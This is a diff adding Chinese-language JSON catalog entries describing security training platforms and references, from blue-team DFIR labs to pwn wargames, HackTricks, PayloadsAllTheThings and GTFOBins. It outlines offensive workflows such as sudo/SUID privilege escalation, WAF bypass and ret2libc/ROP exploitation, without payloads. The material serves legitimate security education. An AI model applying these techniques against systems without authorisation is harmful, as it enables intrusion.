+      "pricing": "提供免费挑战（CyberDefenders Blue Team Labs）；订阅会员可解锁额外内容与职业学习路径。",
+      "summary": "专注蓝队防守与数字取证/应急响应（DFIR）的实战平台：提供可下载的真实取证样本（流量包 PCAP、内存镜像、磁盘镜像、日志等）并配以问答式溯源调查，堪称进攻型靶场的蓝队镜像。",
+      "best_for": [
+        "forensics",
+        "network",
+        "misc",
+        "info-disclosure"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "注册免费账号即可访问蓝队实验并累计积分。"
+        },
+        {
+          "title": "挑选实验或蓝队 CTF",
+          "detail": "每个实验都会给出案情背景简报与可下载的电子取证证据包。"
+        },
+        {
+          "title": "下载并核验取证样本",
+          "detail": "先校验压缩包哈希值，再解压至独立的隔离分析目录。"
+        },
+        {
+          "title": "提交精准调查结论",
+          "detail": "平台通过逐题核对精准指标（哈希、IP、时间戳等）来评估调查结果并计分。"
+        }
+      ],
+      "workflow": [
+        "先通读案情背景与全部问题——问题本身就是你取证排查的行动指南。",
+        "按样本类型选用趁手工具：PCAP 流量用 Wireshark / tshark，内存镜像用 Volatility，磁盘镜像用 Autopsy。",
+        "在多份证据间交叉关联、互为印证，还原完整攻击时间线。",
+        "严格按题目要求格式填写答案，许多题目对大小写与格式极为敏感。"
+      ],
+      "tips": [
+        "把每份下载的样本都当成真实活跃恶意软件对待，务必在隔离虚拟机中开展分析。",
+        "题目常要求精确到秒的时间戳或完整哈希，请直接复制粘贴，切勿手敲。",
+        "极佳的实战演练场，非常适合备考 GCFA / GCIH 等蓝队取证调查类认证。"
+      ],
+      "paths": [
+        {
+          "name": "蓝队 CTF 实战实验",
+          "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+          "covers": [
+            "forensics",
+            "network"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "letsdefend",
+      "name": "LetsDefend",
+      "url": "https://letsdefend.io",
+      "icon": "lucide:shield-check",
+      "kind": "guided labs",
+      "level": "beginner-intermediate",
+      "pricing": "免费版开放有限告警工单；订阅会员可解锁完整 SOC 分析师学习路径及全部调查案例。",
+      "summary": "高度仿真的安全运营中心（SOC）演练平台：在浏览器内置的 SIEM / EDR 控制台中直面拟真告警队列，完成研判调查与闭环处置，手把手磨炼蓝队告警分诊、威胁检测与事件响应能力。",
+      "best_for": [
+        "forensics",
+        "network",
+        "email",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "创建账号后，免费版即可体验告警队列处置与部分基础课程。"
+        },
+        {
+          "title": "打开监控告警队列",
+          "detail": "各类安全告警会涌入仿真 SOC 控制台，并附带终端、日志与邮件上下文。"
+        },
+        {
+          "title": "开展告警溯源调查",
+          "detail": "借助内置工具（日志检索、终端审计、邮件分析、沙箱）研判该告警属于真实告警（True Positive）还是误报（False Positive）。"
+        },
+        {
+          "title": "定性并闭环工单",
+          "detail": "对告警完成分类定性并撰写调查结论，平台将依据你的处置流程打分评估。"
+        }
+      ],
+      "workflow": [
+        "先做告警初筛：搞清触发了哪条规则、涉及哪台主机与用户、因何触发。",
+        "调取关联日志、终端行为与邮件头信息，拼出完整的事件上下文。",
+        "将可疑文件或 URL 投递至内置沙箱引爆分析。",
+        "做出真实告警或误报研判，必要时执行终端隔离遏制，并规范记录工单笔记。"
+      ],
+      "tips": [
+        "严格遵循标准化的分诊响应流程——平台不仅看最终定性，同样考核排查过程。",
+        "邮件安全与终端行为往往指向同一攻击链条，切忌孤立排查，应做好跨数据源关联分析。",
+        "是从蓝队理论顺利过渡到一线 SOC 分析师实战岗位的理想桥梁。"
+      ],
+      "paths": [
+        {
+          "name": "SOC Analyst（SOC 安全分析师）学习路径",
+          "url": "https://letsdefend.io/path/soc-analyst-learning-path",
+          "covers": [
+            "forensics",
+            "network",
+            "email"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "offsec-proving-grounds",
+      "name": "OffSec Proving Grounds",
+      "url": "https://www.offsec.com/labs/",
+      "icon": "lucide:target",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "Proving Grounds Play 免费（提供社区贡献靶机）；Proving Grounds Practice 为付费订阅（提供 OffSec 官方审定的 OSCP 风格靶机）。",
+      "summary": "OffSec 官方出品的实战攻防靶场。Play 版免费提供轮换的社区靶机；Practice 版则精选高度贴合 OSCP 考纲的靶机并配套官方复现攻略，是全网最接近真实 OSCP 考试环境的演练平台。",
+      "best_for": [
+        "linux-privesc",
+        "windows-privesc",
+        "web",
+        "active-directory",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "选择 Play 或 Practice 版本",
+          "detail": "Play 免费但限制并发靶机数量；Practice 为订阅制，内容全面对标 OSCP。"
+        },
+        {
+          "title": "下载 VPN 配置包",
+          "detail": "使用平台提供的 OpenVPN 配置文件，从本地 Kali 连入靶场网络。",
+          "command": "sudo openvpn ~/Downloads/pg.ovpn && ip a show tun0"
+        },
+        {
+          "title": "启动目标靶机",
+          "detail": "在控制台启动靶机，获取目标 IP 以及难度评级（Practice 版提供）。"
+        },
+        {
+          "title": "提交 Flag",
+          "detail": "拿下 local.txt 与 proof.txt 后在控制台提交得分；Practice 版同时提供提示与官方通关攻略。"
+        }
+      ],
+      "workflow": [
+        "有条不紊地开展枚举——PG 靶机更看重扎实全面的服务枚举，而非花哨冷门的奇技淫巧。",
+        "先夺取初始立足点读取 local.txt，随后提权拿下 proof.txt。",
+        "若将其作为 OSCP 备考靶场，请主动克制使用 Metasploit，提前适应考试规则限制。",
+        "务必在独立通关后再查阅官方攻略，用于打磨和优化个人渗透方法论。"
+      ],
+      "tips": [
+        "Practice 靶机标注了作者与难度评级，其中 OffSec 官方出题的靶机最贴近真实考题风格。",
+        "OSCP 考试严格限制自动化利用工具，在 PG 刻意练习纯手工打法能帮你养成过硬的应试习惯。",
+        "全程保持严谨的笔记与截图规范——这正是撰写高质量 OSCP 考试报告的核心能力。"
+      ],
+      "paths": [
+        {
+          "name": "Proving Grounds（官方实战靶场）",
+          "url": "https://www.offsec.com/labs/",
+          "covers": [
+            "linux-privesc",
+            "windows-privesc",
+            "active-directory",
+            "web"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pwn-college",
+      "name": "pwn.college",
+      "url": "https://pwn.college",
+      "icon": "lucide:graduation-cap",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "免费开放，由亚利桑那州立大学（ASU）出品。",
+      "summary": "一套免费、高校级的二进制漏洞利用与底层安全系统课程。通过结构化的「道场（Dojo）」与模块体系，带你从汇编语言和 Shellcode 一路进阶到堆利用、内核安全等高阶主题，配套数百道自动判分题目。",
+      "best_for": [
+        "pwn",
+        "reverse",
+        "linux-privesc",
+        "kernel",
+        "buffer-overflow",
+        "use-after-free",
+        "format-string"
+      ],
+      "getting_started": [
+        {
+          "title": "注册并绑定身份",
+          "detail": "注册账号并关联指定的身份认证方式，以便同步记录各道场的通关进度。"
+        },
+        {
+          "title": "从入门道场起步",
+          "detail": "在正式上手漏洞利用之前，先完成程序交互、汇编与内存基础等前置模块。"
+        },
+        {
+          "title": "启动靶题环境",
+          "detail": "每道题目都会分配独立的在线工作区（Web 版 VS Code / 终端），并预置好目标二进制程序。"
+        },
+        {
+          "title": "夺取并提交 Flag",
+          "detail": "利用目标程序漏洞读取 Flag 文件，提交后即可记录为已解题。"
+        }
+      ],
+      "workflow": [
+        "先观看对应模块的精讲课程，再按顺序攻克该模块的配套题目。",
+        "使用 GDB / pwndbg 分析每个二进制程序，吃透题目设计的核心利用原语。",
+        "针对给定目标环境，用 pwntools 编写漏洞利用脚本。",
+        "按道场顺序稳步推进——后续高阶模块都建立在前期原语的基础之上。"
+      ],
+      "tips": [
+        "在线工作区已预装完整工具链与对应版本的 libc，建议直接在此编写 EXP，避免环境偏差。",
+        "堆利用模块强依赖版本号，务必贴合题目自带 glibc 的内存管理机制。",
+        "这是一门完整的体系化课程，请把它当作系统教材来学，而非零散的 CTF 刷题集。"
+      ],
+      "paths": [
+        {
+          "name": "Dojos（全部道场课程）",
+          "url": "https://pwn.college/dojos",
+          "covers": [
+            "pwn",
+            "reverse",
+            "buffer-overflow",
+            "use-after-free",
+            "kernel"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "cryptohack",
+      "name": "CryptoHack",
+      "url": "https://cryptohack.org",
+      "icon": "lucide:lock",
+      "kind": "wargame",
+      "level": "intermediate-advanced",
+      "pricing": "免费。",
+      "summary": "以实战攻防驱动的游戏化现代密码学训练平台，涵盖分组密码、RSA、椭圆曲线、Diffie-Hellman 等核心方向，全程基于 Python 解题，是培养密码攻击直觉的首选阵地。",
+      "best_for": [
+        "crypto",
+        "weak-crypto",
+        "blockchain"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "创建账号以追踪解题记录和各密码分类的通关进度。"
+        },
+        {
+          "title": "从 Introduction / General 起步",
+          "detail": "在切入偏重数论的密码攻击前，先通过入门章节掌握编码、XOR 及常用工具链。"
+        },
+        {
+          "title": "借助 Python 脚本实战",
+          "detail": "题目通常要求使用 Python 搭配 pycryptodome 编写解题脚本（多数需与远程交互服务通信）。"
+        },
+        {
+          "title": "提交 Flag 得分",
+          "detail": "Flag 格式为 crypto{...}，攻破密码体制还原出明文后提交即可计分。"
+        }
+      ],
+      "workflow": [
+        "通读题目的密码学实现与参数设置，锁定对应的脆弱点类型。",
+        "在 Python 中编写攻击原型；遇到交互式题目时，用 pwntools 或原生 socket 对接远程服务。",
+        "先在本地用已知测试值验证攻击脚本无误，再打向远程目标。",
+        "循序渐进，从对称密码一路进阶至 RSA 与椭圆曲线密码板块。"
+      ],
+      "tips": [
+        "提前装好 pycryptodome 与 sympy——绝大多数题目靠简短脚本即可拿下，不必手算硬推。",
+        "RSA 与 ECC 的 Starter 题集浓缩了各类密码学 CTF 中的高频经典攻击手法，务必吃透。",
+        "整理并沉淀自己的解题脚本库，它们很快会成为你在赛场上即插即用的攻击原语。"
+      ],
+      "paths": [
+        {
+          "name": "全部密码学题库分类",
+          "url": "https://cryptohack.org/challenges/",
+          "covers": [
+            "crypto",
+            "weak-crypto"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "exploit-education",
+      "name": "Exploit Education",
+      "url": "https://exploit.education",
+      "icon": "lucide:microchip",
+      "kind": "vulnerable app",
+      "level": "intermediate-advanced",
+      "pricing": "免费且开源。",
+      "summary": "提供可离线下载的靶机镜像（Phoenix、Nebula、Fusion），以循序渐进、文档完备的方式教授内存破坏与权限提升基础。其中 Phoenix 是经典 Protostar 的现代 32/64 位继任版本。",
+      "best_for": [
+        "pwn",
+        "buffer-overflow",
+        "format-string",
+        "linux-privesc",
+        "integer-overflow"
+      ],
+      "getting_started": [
+        {
+          "title": "下载靶机镜像",
+          "detail": "优先获取现代版 Phoenix 镜像；Nebula 侧重权限提升，Fusion 则面向进阶漏洞利用。"
+        },
+        {
+          "title": "在隔离网络中启动",
+          "detail": "在 VirtualBox 或 VMware 中配置仅主机（Host-Only）网络运行，并使用官方文档提供的凭据登录。"
+        },
+        {
+          "title": "定位靶题程序与源码",
+          "detail": "所有靶题二进制程序均位于固定目录下，官网也为每一关附上了完整源码。"
+        },
+        {
+          "title": "本地完成漏洞利用",
+          "detail": "每一关的目标都是劫持程序执行流或读取受保护数据，全程本地演练，无在线计分板。"
+        }
+      ],
+      "workflow": [
+        "直接对照官网公开的该关源码，精准定位漏洞成因。",
+        "在 GDB 中复现程序崩溃，再精细构造输入以接管控制流。",
+        "根据靶机架构编写对应的利用代码（Shellcode、ret2libc 或 ROP）。",
+        "按栈溢出、格式化字符串到堆利用的路线逐步升级打怪。"
+      ],
+      "tips": [
+        "Phoenix 同时内置 32 位与 64 位编译版本，可按需选择目标架构专项演练。",
+        "官方刻意公开源码，旨在让你聚焦漏洞利用底层机制，而不必把精力耗在逆向分析上。",
+        "在挑战 pwn.college 中更硬核的无源码堆题之前，它是极佳的过渡桥梁。"
+      ],
+      "paths": [
+        {
+          "name": "Phoenix（内存破坏基础）",
+          "url": "https://exploit.education/phoenix/",
+          "covers": [
+            "pwn",
+            "buffer-overflow",
+            "format-string"
+          ]
+        },
+        {
+          "name": "Nebula（Linux 权限提升）",
+          "url": "https://exploit.education/nebula/",
+          "covers": [
+            "linux-privesc",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ctftime",
+      "name": "CTFtime",
+      "url": "https://ctftime.org",
+      "icon": "lucide:trophy",
+      "kind": "ctf platform",
+      "level": "all levels",
+      "pricing": "免费。",
+      "summary": "全球 CTF 赛事、战队与积分榜的权威索引平台。它本身不托管题目，而是用来发现正在进行和即将开赛的 CTF、查阅赛后 Write-up 以及追踪战队战绩——是从单人刷题迈向团队竞技的必备枢纽。",
+      "best_for": [
+        "pwn",
+        "web",
+        "crypto",
+        "reverse",
+        "forensics",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "浏览近期赛事日历",
+          "detail": "赛事日历收录了所有已登记的 CTF，清晰标注赛制（解题模式 Jeopardy / 攻防对抗 Attack-Defense）、权重与起止时间。"
+        },
+        {
+          "title": "创建或加入战队",
+          "detail": "注册或加入战队主页，参加加权赛事获得的积分将自动累计至战队年度全球排名。"
+        },
+        {
+          "title": "前往主办方平台报名",
+          "detail": "通过赛事详情页跳转至主办方独立比赛平台完成报名与正式答题。"
+        },
+        {
+          "title": "研读往届赛事 Write-up",
+          "detail": "赛后平台会按题目聚合各路选手的 Write-up，对照复盘是快速拔高实战水平的捷径。"
+        }
+      ],
+      "workflow": [
+        "结合所在时区与自身实力，按赛事权重筛选合适的比赛。",
+        "开赛前提前协调队员，按各自擅长方向做好题型分工。",
+        "在主办方平台上全力答题，CTFtime 仅用于赛事发现与排名权重参考。",
+        "赛后及时撰写或研读 Write-up，把每一道题的解法沉淀为可复用的技术积累。"
+      ],
+      "tips": [
+        "赛事「权重（Weight）」决定了成绩对全球排名的加成系数——权重越高，往往意味着赛题难度越大、强队越云集。",
+        "攻防对抗赛（Attack-Defense）不仅考解题，更考验基础设施运维与服务快速修补能力。",
+        "坚持维护战队共享笔记与 Write-up 仓库，持续复利的知识库才是参赛最大的收获。"
+      ],
+      "paths": [
+        {
+          "name": "近期赛事日历",
+          "url": "https://ctftime.org/event/list/upcoming",
+          "covers": [
+            "pwn",
+            "web",
+            "crypto",
+            "reverse",
+            "forensics"
+          ]
+        },
+        {
+          "name": "赛事 Write-up 归档库",
+          "url": "https://ctftime.org/writeups",
+          "covers": [
+            "pwn",
+            "web",
+            "crypto",
+            "reverse",
+            "forensics"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "pwnable",
+      "name": "pwnable.kr / pwnable.tw",
+      "url": "https://pwnable.kr",
+      "icon": "lucide:binary",
+      "kind": "wargame",
+      "level": "intermediate-advanced",
+      "pricing": "免费。",
+      "summary": "两大经久不衰的经典二进制漏洞利用演练场。pwnable.kr 上手亲和，采用基于 SSH 的主题分级闯关；pwnable.tw 难度陡升，聚焦开启现代缓解机制的远程服务利用。两者衔接起来，完整覆盖 Pwn 方向的学习曲线。",
+      "best_for": [
+        "pwn",
+        "reverse",
+        "buffer-overflow",
+        "use-after-free",
+        "format-string",
+        "integer-overflow"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号（pwnable.tw）/ 选关起步（pwnable.kr）",
+          "detail": "pwnable.kr 按难度阶梯划分关卡（从 Toddler's Bottle 起步）；pwnable.tw 则需先注册账号方可提交 Flag。"
+        },
+        {
+          "title": "连接靶题环境",
+          "detail": "pwnable.kr 关卡通过 SSH 登录进入；pwnable.tw 题目则是远程开放服务，需通过 nc 连接交互。",
+          "command": "ssh <level>@pwnable.kr -p2222"
+        },
+        {
+          "title": "获取目标二进制文件",
+          "detail": "将题目二进制文件（以及附带的 libc，如有）下载到本地以便静态逆向与动态调试。"
+        },
+        {
+          "title": "打通远程利用",
+          "detail": "先在本地用 pwntools 调试好利用脚本，再切换至远程真实服务打通并夺取 Flag。"
+        }
+      ],
+      "workflow": [
+        "拉取目标程序及配套 libc，先用 checksec 检查二进制安全保护机制。",
+        "逆向分析程序逻辑，定位漏洞点及可构建的利用原语。",
+        "编写 pwntools 利用脚本；涉及堆利用或 ret2libc 时，务必严格对齐远程 libc 版本。",
+        "向远程目标发起利用，拿到 Flag 后提交计分。"
+      ],
+      "tips": [
+        "pwnable.tw 会提供精确匹配的 libc，建议配合对应版本的 loader 加载调试，确保本地与远程偏移完全一致。",
+        "建议从 pwnable.kr 的 Toddler's Bottle 入门，熟练掌握 ret2libc 与 ROP 后再进阶挑战 pwnable.tw。",
+        "善用 pwntools 的 process / remote 切换模式自动化交互，一套脚本即可无缝兼容本地调试与远程打靶。"
+      ],
+      "paths": [
+        {
+          "name": "pwnable.kr 靶题列表",
+          "url": "https://pwnable.kr/play.php",
+          "covers": [
+            "pwn",
+            "reverse",
+            "buffer-overflow"
+          ]
+        },
+        {
+          "name": "pwnable.tw 挑战题库",
+          "url": "https://pwnable.tw/challenge/",
+          "covers": [
+            "pwn",
+            "use-after-free",
+            "format-string"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "btlo",
+      "name": "Blue Team Labs Online",
+      "url": "https://blueteamlabs.online",
+      "icon": "lucide:shield",
+      "kind": "practice range",
+      "level": "intermediate-advanced",
+      "pricing": "提供免费挑战题；订阅 Pro 会员可解锁实战调查实验及完整题库。",
+      "summary": "专注于安全防御的实战平台，提供涵盖数字取证与应急响应（DFIR）、SIEM 日志分析、威胁情报、恶意软件分析与钓鱼溯源的单点挑战和多阶段深度调查，支持在线浏览器靶场与离线素材题，按提交答案自动判分。",
+      "best_for": [
+        "forensics",
+        "network",
+        "email",
+        "misc"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "注册即可免费参与问答式的「挑战题（Challenges）」，升级 Pro 后将解锁沉浸式实操「调查实验（Investigations）」。"
+        },
+        {
+          "title": "选择挑战题或调查实验",
+          "detail": "挑战题会提供取证素材与问题清单；调查实验则直接在浏览器中拉起一台预装全套分析工具的专用主机。"
+        },
+        {
+          "title": "剖析取证素材",
+          "detail": "选用恰当的分析工具，对日志、PCAP 流量包、内存镜像或恶意样本展开排查。"
+        },
+        {
+          "title": "提交答案获取评分",
+          "detail": "每道小题单独计分，重复试错可能扣分，提交前务必核对确认。"
+        }
+      ],
+      "workflow": [
+        "先通读事件背景与全部问题，明确调查范围后再动手翻查素材。",
+        "针对不同证据类型调用对应分析工具，逐步还原完整的攻击时间线。",
+        "在提交结论前，尽量通过多源证据交叉印证每一条发现。",
+        "以真实应急响应报告的标准沉淀调查记录，养成严谨的取证习惯。"
+      ],
+      "tips": [
+        "答案通常对大小写和格式敏感，且多次试错会扣分，提交前请反复复核。",
+        "相比问答式挑战题，Pro 版的调查实验更贴近真实的应急响应工作流。",
+        "可与 CyberDefenders、LetsDefend 搭配轮换练习，构建全面的蓝队防御实战能力。"
+      ],
+      "paths": [
+        {
+          "name": "挑战题与调查实验目录",
+          "url": "https://blueteamlabs.online/home/challenges",
+          "covers": [
+            "forensics",
+            "network",
+            "email"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "vulnerability-lab",
+      "name": "Vulnerability-Lab",
+      "url": "https://www.vulnerability-lab.com",
+      "icon": "lucide:shield-alert",
+      "kind": "research & advisories",
+      "level": "intermediate-advanced",
+      "pricing": "免费查阅，由 Evolution Security GmbH 运营，集漏洞研究、安全通告与负责任披露协调于一体。",
+      "summary": "它并非攻防靶场，而是一个漏洞研究与负责任披露平台：汇聚了附带 PoC 的公开漏洞通告库、研究员社区与积分排行、漏洞赏金项目名录，以及新漏洞的提交与协调通道，适合作为研究真实世界漏洞通告与披露流程的一手参考源。",
+      "best_for": [
+        "web",
+        "rce",
+        "info-disclosure",
+        "supply-chain",
+        "auth-bypass"
+      ],
+      "getting_started": [
+        {
+          "title": "按分类浏览安全通告",
+          "detail": "漏洞通告按 Web 应用、移动端、远程、本地、厂商及网站等维度归类，每条均标注风险等级并附带 PoC。"
+        },
+        {
+          "title": "研读 PoC 与技术报告",
+          "detail": "点开具体通告，深入研究漏洞类型、受影响产品版本以及概念验证代码（PoC）。"
+        },
+        {
+          "title": "注册账号参与社区",
+          "detail": "创建账号后即可提交原创漏洞发现，并进入安全研究员排行榜。"
+        },
+        {
+          "title": "查阅赏金项目或提交漏洞",
+          "detail": "通过「Bug Bounty List」查找合法授权的赏金项目，或使用「Submit」流程对原创漏洞发起负责任披露协调。"
+        }
+      ],
+      "workflow": [
+        "将其视为漏洞语料库：选定某类产品或漏洞类型，通读相关通告以提炼真实世界的利用模式。",
+        "挑选感兴趣的通告，在本地隔离实验环境（如 Vulhub 或自建服务）中复现，严禁直接对线上目标测试。",
+        "若开展原创挖掘，请严格遵循平台的提交与披露协调流程，并依据赏金列表确认授权测试范围。",
+        "将通告与对应的 CVE 编号交叉索引，便于同 CVEDeck 中的漏洞条目建立关联。"
+      ],
+      "tips": [
+        "这是一个漏洞披露与通告站点，而非演练沙箱——未经明确授权，严禁对其中提及的任何第三方线上系统进行测试。",
+        "库中收录的均为真实 PoC，仅限在你拥有合法控制权的自有环境中验证。",
+        "非常适合学习规范的安全通告撰写方式以及负责任披露的实际运作流程。"
+      ],
+      "paths": [
+        {
+          "name": "Web 应用安全通告库",
+          "url": "https://www.vulnerability-lab.com/show.php?cat=webapp",
+          "covers": [
+            "web",
+            "rce",
+            "info-disclosure"
+          ]
+        },
+        {
+          "name": "漏洞赏金项目名录",
+          "url": "https://www.vulnerability-lab.com/list-of-bug-bounty-programs.php",
+          "covers": [
+            "web"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hacking-lab",
+      "name": "Hacking-Lab (CyberLab Cyber Range)",
+      "url": "https://hacking-lab.com",
+      "icon": "lucide:school",
+      "kind": "practice range",
+      "level": "all levels",
+      "pricing": "提供免费练习题与公开赛事；团队及企业级网络靶场培训由 Compass Security 收费提供。",
+      "summary": "由瑞士 Compass Security 打造的在线网络攻防靶场（此处将「CyberLab」对应至 Hacking-Lab）。平台提供浏览器直连的多方向练习题（Web、密码学、数字取证、逆向工程）与 Flag 计分板，并支持托管 CTF 赛事与攻防演练，免费练习无需配置本地 VPN。",
+      "best_for": [
+        "web",
+        "crypto",
+        "forensics",
+        "reverse",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "注册账号",
+          "detail": "在 hacking-lab.com 注册账号，完成后即可直接解锁免费练习题库。"
+        },
+        {
+          "title": "打开练习题库目录",
+          "detail": "挑选免费题目或启动个人实验环境，需要命令行时可直接使用内置的浏览器终端。"
+        },
+        {
+          "title": "解题并提交 Flag",
+          "detail": "直接在浏览器中完成攻防演练，提交 Flag 即可计分并记录通关状态。"
+        },
+        {
+          "title": "参与线上 CTF 赛事",
+          "detail": "平台赛事配备专属赛题、动态计分机制与独立榜单，可自由选择加入公开排行或保持私密参赛。"
+        }
+      ],
+      "workflow": [
+        "按技术方向挑选免费练习题，仔细阅读题目背景说明。",
+        "借助内置浏览器靶场与终端，或结合本地工具链对目标展开测试。",
+        "提交 Flag 推进进度，所有积分与完成情况都会自动关联至个人账号。",
+        "积极报名平台托管的 CTF 赛事，在限时对抗中检验实战水准。"
+      ],
+      "tips": [
+        "免费练习题库完全基于浏览器运行，上手无需额外配置 VPN 或 LiveCD。",
+        "CTF 赛事成绩与日常免费练习的通关进度相互独立统计。",
+        "提示：市面上另有若干产品也名为「CyberLab」，本条目收录的是业内知名度最高、支持最完善的 Compass Security 旗下 Hacking-Lab 网络靶场。"
+      ],
+      "paths": [
+        {
+          "name": "免费练习题库",
+          "url": "https://hacking-lab.com/training/practice/",
+          "covers": [
+            "web",
+            "crypto",
+            "forensics",
+            "reverse"
+          ]
+        },
+        {
+          "name": "CTF 赛事专区",
+          "url": "https://hacking-lab.com/ctf/",
+          "covers": [
+            "web",
+            "crypto",
+            "reverse",
+            "forensics"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "hacktricks",
+      "name": "HackTricks",
+      "url": "https://book.hacktricks.wiki",
+      "icon": "lucide:book-open",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "免费开放。",
+      "summary": "进攻性安全领域事实上的实战手册：内容详尽、以方法论为导向，全面覆盖各类服务、平台及权限提升路径的渗透测试笔记。整体结构贴合真实渗透流程，带你从端口发现一路打到拿下权限。",
+      "best_for": [
+        "linux-privesc",
+        "windows-privesc",
+        "active-directory",
+        "web",
+        "cloud",
+        "network"
+      ],
+      "getting_started": [
+        {
+          "title": "收藏两大知识库入口",
+          "detail": "主站 HackTricks（常规渗透方法论）与云安全专题（HackTricks Cloud）分设独立站点，按需查阅即可。"
+        },
+        {
+          "title": "按端口与服务精准检索",
+          "detail": "扫描发现开放端口后，直接翻开对应服务的 HackTricks 页面，即可获取完整的信息枚举与漏洞利用核查清单。"
+        },
+        {
+          "title": "对照提权核查清单排查",
+          "detail": "站内的 Linux 与 Windows 本地提权指南结构清晰，适合拿到初始立足点后从上到下逐项排查。"
+        }
+      ],
+      "workflow": [
+        "将端口与服务扫描结果映射到对应页面，逐条推进枚举与测试清单。",
+        "把它当作打靶过程中的随时速查字典，而不必当作教材从头到尾通读。",
+        "该知识库更新频繁，执行示例命令前注意核对是否与你本机工具版本兼容。",
+        "配合 PayloadsAllTheThings 联动使用，需要具体攻击载荷时直接信手拈来。"
+      ],
+      "tips": [
+        "站点镜像偶有变更，官方权威主站为 book.hacktricks.wiki。",
+        "其中的 Windows 本地提权与 Active Directory（域渗透）章节堪称全网最全面的实战清单之一。",
+        "将其视为思路启发而非金科玉律，落地前务必验证具体手法是否适用于目标版本。"
+      ],
+      "paths": [
+        {
+          "name": "HackTricks（渗透测试主站）",
+          "url": "https://book.hacktricks.wiki/en/index.html",
+          "covers": [
+            "linux-privesc",
+            "windows-privesc",
+            "active-directory",
+            "web"
+          ]
+        },
+        {
+          "name": "HackTricks Cloud（云安全专题）",
+          "url": "https://cloud.hacktricks.wiki/en/index.html",
+          "covers": [
+            "cloud",
+            "containers"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "payloadsallthethings",
+      "name": "PayloadsAllTheThings",
+      "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+      "icon": "lucide:scroll-text",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "免费且开源。",
+      "summary": "精选收录各类常见 Web 与注入漏洞攻击载荷（Payload）、绕过技巧及渗透方法论的开源宝库。当你已锁定漏洞类型、急需即拿即用的实战载荷时，这里是首选军火库。",
+      "best_for": [
+        "web",
+        "sqli",
+        "xss",
+        "ssti",
+        "xxe",
+        "command-injection",
+        "ssrf",
+        "file-upload"
+      ],
+      "getting_started": [
+        {
+          "title": "在 GitHub 浏览或克隆仓库",
+          "detail": "每种漏洞类型均设有独立目录，其 README 文档系统整理了对应载荷与利用手法。"
+        },
+        {
+          "title": "定位目标漏洞目录",
+          "detail": "按漏洞类别进入相应目录（如 SQL Injection、Server Side Template Injection），快速查阅精选 Payload 及 WAF 绕过方案。"
+        },
+        {
+          "title": "结合场景微调载荷",
+          "detail": "库中载荷仅作为起点，发送前需结合目标的编码规则与注入上下文做针对性改写。"
+        }
+      ],
+      "workflow": [
+        "先判明漏洞类型，直接定位至对应目录。",
+        "依据目标技术栈筛选匹配的载荷（例如 SSTI 对应的模板引擎、SQL 注入对应的数据库类型）。",
+        "在 Burp Repeater 中反复调试载荷，根据过滤规则逐步优化绕过。",
+        "建议 Fork 一份专属副本，持续补充自己实战打磨出的定制化载荷与笔记。"
+      ],
+      "tips": [
+        "务必选用精准匹配技术栈的 Payload——面向 Jinja2 的 SSTI 载荷在 Twig 环境下根本不会生效。",
+        "当常规载荷被拦截时，各目录下的 WAF 绕过章节往往藏着破局妙招。",
+        "与 PortSwigger 的漏洞原理教程、HackTricks 的渗透方法论形成绝佳互补。"
+      ],
+      "paths": [
+        {
+          "name": "GitHub 主仓库",
+          "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+          "covers": [
+            "sqli",
+            "xss",
+            "ssti",
+            "xxe",
+            "command-injection",
+            "ssrf"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "gtfobins",
+      "name": "GTFOBins",
+      "url": "https://gtfobins.github.io",
+      "icon": "lucide:shell",
+      "kind": "knowledge base",
+      "level": "intermediate-advanced",
+      "pricing": "免费且开源。",
+      "summary": "一份支持快速检索的 Unix 原生二进制程序滥用速查表，专门用于绕过本地安全限制——包括逃逸受限 Shell、借助 sudo / SUID 实现权限提升以及任意文件读写，是 Linux 提权阶段的必备利器。",
+      "best_for": [
+        "linux-privesc",
+        "privesc",
+        "sandbox-escape"
+      ],
+      "getting_started": [
+        {
+          "title": "检索可用二进制程序",
+          "detail": "在站内搜索你在目标机上可调用的程序（如拥有 sudo 权限、带 SUID 位或处于受限 Shell 中的二进制文件）。"
+        },
+        {
+          "title": "选定对应的滥用功能",
+          "detail": "按所需功能筛选条目，例如 Shell、Sudo、SUID、文件读写或命令执行等。"
+        },
+        {
+          "title": "套用单行命令落地执行",
+          "detail": "复制与当前权限上下文严格匹配的调用语句（如 Sudo 专属写法），直接在目标机上执行。"
+        }
+      ],
+      "workflow": [
+        "在目标主机上枚举当前用户的 sudo 权限（sudo -l）及带 SUID 位的二进制程序。",
+        "将筛出的候选程序逐一对照 GTFOBins，寻找可用的提权原语。",
+        "选用对应功能标签（Sudo / SUID）下的单行命令获取高权限 Shell 或读取敏感文件。",
+        "结合 LinPEAS 枚举结果联动核查，可迅速锁定具备利用价值的程序。"
+      ],
+      "tips": [
+        "务必按实际调用方式选择对应标签——Sudo 与 SUID 场景下的利用参数截然不同。",
+        "并非表内所有程序都存在于目标系统或拥有特殊权限，利用前务必先行核实。",
+        "Windows 平台下的同类对标项目为 LOLBAS。"
